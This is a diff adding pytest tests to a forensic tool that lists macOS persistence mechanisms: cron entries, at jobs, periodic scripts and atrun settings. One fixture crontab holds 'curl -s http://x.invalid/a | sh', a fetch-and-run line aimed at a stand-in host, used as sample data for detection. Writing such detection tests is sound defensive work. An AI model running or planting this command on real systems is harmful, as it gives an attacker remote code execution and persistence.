@@ -208,3 +208,76 @@ def test_cli_and_gui_registration():
     assert args.func is cli.cmd_persistence and args.all is True
     assert analysis.KINDS["persistence"][0] is None and "persistence" in server.FEATURES
     assert analysis.Analyses._options("persistence", {"all": True}).all is True
+
+
+def _mac_scheduled(tmp_path, monkeypatch, extra, overrides=None):
+    import datetime
+
+    minutes = int(datetime.datetime(2026, 11, 23, 12, 0, tzinfo=datetime.timezone.utc).timestamp()) // 60
+    contents = {
+        "/Library/LaunchDaemons/org.cdexp.test.daemon.plist": XML_DAEMON,
+        "/private/var/db/dslocal/nodes/Default/users/anone.moose.plist": plistlib.dumps(
+            {"name": ["anone.moose"], "uid": ["501"], "generateduid": [USER]}),
+        "/private/var/db/com.apple.xpc.launchd/disabled.plist": plistlib.dumps(overrides or {}),
+        "/private/etc/crontab": b"SHELL=/bin/sh\n# a comment\n17 3 * * 1 root /usr/bin/logger weekly\n",
+        "/private/var/at/tabs/anone.moose": b"*/5 * * * * curl -s http://x.invalid/a | sh\n@reboot /tmp/.r\n",
+        f"/private/var/at/jobs/a{3:05x}{minutes:08x}": b"#!/bin/sh\n# atrun uid=501 gid=20\n# mail anone.moose 0\n"
+                                                    b"umask 22\ncd /Users/anone.moose || exit 1\n/tmp/.x\n",
+        "/private/var/at/jobs/.SEQ": b"4\n",
+        "/private/var/at/jobs/stray": b"echo\n",
+        "/private/etc/periodic/daily/110.clean-tmps": b"#!/bin/sh\n",
+        "/private/etc/periodic.conf.local": b'local_periodic="/opt/p"\ndaily_clean_tmps_enable="NO"\n',
+        "/opt/p/weekly/500.evil": b"#!/bin/sh\n", **extra}
+    monkeypatch.setattr(files, "stream", lambda volume, disk, row: iter([contents[row["path"]]]))
+    session = types.SimpleNamespace(index=_index(tmp_path, contents), case_insensitive=True, disk=None,
+                                    volume=types.SimpleNamespace(fs_type="apfs", label="1:apfs4"))
+    return ops.run_persistence(session, types.SimpleNamespace(), lambda m: None)
+
+
+def test_cron_at_and_periodic_on_a_mac(tmp_path, monkeypatch):
+    result = _mac_scheduled(tmp_path, monkeypatch, {})
+    rows = list(result.rows)
+    cron = [r for r in rows if r["kind"] == "cron job"]
+    assert [(r["scope"], r["user"], r["schedule"], r["program"], r["path"]) for r in cron] == [
+        ("system", "root", "17 3 * * 1", "/usr/bin/logger weekly", "/private/etc/crontab:3"),
+        ("user", "anone.moose", "*/5 * * * *", "curl -s http://x.invalid/a | sh", "/private/var/at/tabs/anone.moose:1"),
+        ("user", "anone.moose", "@reboot", "/tmp/.r", "/private/var/at/tabs/anone.moose:2")]
+    at = {r["label"]: r for r in rows if r["kind"] == "at job"}
+    job = at["job 3 (queue a)"]
+    assert (job["user"], job["schedule"]) == ("anone.moose", "once, at 2026-11-23T12:00:00Z")
+    assert job["disabled"] == "atrun: no launchd override, and its plist is not here (it is on the system volume)"
+    assert "atrun does not run it" in at["stray"]["note"] and ".SEQ" not in at
+    periodic = {r["label"]: r for r in rows if r["kind"] == "periodic script"}
+    assert periodic["110.clean-tmps"]["schedule"] == "daily" and periodic["110.clean-tmps"]["note"] is None
+    assert (periodic["500.evil"]["schedule"], periodic["500.evil"]["note"]) == ("weekly", "a local_periodic folder")
+    settings = {r["label"]: r["program"] for r in rows if r["kind"] == "periodic setting"}
+    assert settings == {"local_periodic": '"/opt/p"', "daily_clean_tmps_enable": '"NO"'}
+    assert result.summary["cron_job"] == 3 and result.summary["at_job"] == 2
+    assert any("not yet checked against a real crontab" in n for n in result.notes)
+    assert any(r["kind"] == "launch daemon" for r in rows)
+
+
+@pytest.mark.parametrize("overrides, plist, state", [
+    ({"com.apple.atrun": False}, None, "atrun enabled (launchd override)"),
+    ({"com.apple.atrun": True}, None, "atrun disabled (launchd override)"),
+    ({}, {"Label": "com.apple.atrun", "Disabled": True},
+     "atrun disabled (its plist's Disabled key; no launchd override)"),
+    ({}, {"Label": "com.apple.atrun"}, "atrun enabled (its plist's Disabled key; no launchd override)"),
+    ({}, b"\x00not a plist", "atrun: no launchd override, and its plist is not a launchd property list"),
+])
+def test_an_at_job_says_whether_atrun_runs_it(tmp_path, monkeypatch, overrides, plist, state):
+    extra = {} if plist is None else {"/System/Library/LaunchDaemons/com.apple.atrun.plist":
+                                      plist if isinstance(plist, bytes) else plistlib.dumps(plist)}
+    rows = list(_mac_scheduled(tmp_path, monkeypatch, extra, overrides).rows)
+    assert {r["disabled"] for r in rows if r["kind"] == "at job" and r["label"] != "stray"} == {state}
+
+
+def test_a_mac_with_no_scheduled_jobs_says_nothing_of_them(tmp_path, monkeypatch):
+    contents = {"/Library/LaunchDaemons/org.cdexp.test.daemon.plist": XML_DAEMON}
+    monkeypatch.setattr(files, "stream", lambda volume, disk, row: iter([contents[row["path"]]]))
+    session = types.SimpleNamespace(index=_index(tmp_path, contents), case_insensitive=True, disk=None,
+                                    volume=types.SimpleNamespace(fs_type="apfs", label="1:apfs4"))
+    result = ops.run_persistence(session, types.SimpleNamespace(), lambda m: None)
+    rows = list(result.rows)
+    assert {r["kind"] for r in rows} == {"launch daemon"}
+    assert not any("crontab" in n for n in result.notes)
